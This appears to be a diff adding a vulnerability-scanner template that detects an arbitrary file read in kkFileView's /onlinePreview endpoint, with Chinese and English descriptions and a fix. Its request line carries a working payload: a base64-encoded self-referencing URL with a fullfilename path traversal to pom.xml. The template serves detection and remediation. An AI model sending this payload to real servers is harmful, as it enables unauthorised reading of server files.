@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-kkfileview-onlinepreview
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /onlinePreview?url=aHR0cDovLzEyNy4wLjAuMS8/ZnVsbGZpbGVuYW1lPS4uLy4uLy4uLy4uL3BvbS54bWw=
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 'url 参数指向自身并携带 fullfilename 目录穿越读取 pom.xml'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: "<input hidden id=\"textData\" value=\""
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: [java]
+Tags: [fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: kkFileView onlinePreview 任意文件读取
+    Description: |
+      kkFileView 文档在线预览的 /onlinePreview 接口未校验 url 参数，攻击者可让服务端拉取自身地址并借助 fullfilename 参数目录穿越，读取服务器任意文件。
+      判定依据：预览页响应包含 <input hidden id="textData" value=" 输入域，说明文件内容被预览器加载。
+      已知边界：探测值以 http://127.0.0.1/ 指向本机，要求 kkFileView 监听 80 端口；其余端口需调整内嵌 URL；已修补版本不命中。
+    Solution: |
+      升级 kkFileView 官方修复版本；对 url 参数做域名白名单校验并禁用 fullfilename 穿越。
+    AffectedProducts: kkFileView 文档管理系统
+  en:
+    Name: kkFileView onlinePreview Arbitrary File Read
+    Description: |
+      The /onlinePreview endpoint of kkFileView does not validate the url parameter; an attacker can make the server fetch itself with a fullfilename traversal and read arbitrary files.
+      Detection: preview response containing <input hidden id="textData" value=" indicates the file content was loaded.
+      Limits: probe uses http://127.0.0.1/, so kkFileView must listen on port 80; adjust the embedded URL for other ports; patched versions do not match.
+    Solution: |
+      Upgrade kkFileView; whitelist the url parameter domain and block fullfilename traversal.
+    AffectedProducts: kkFileView
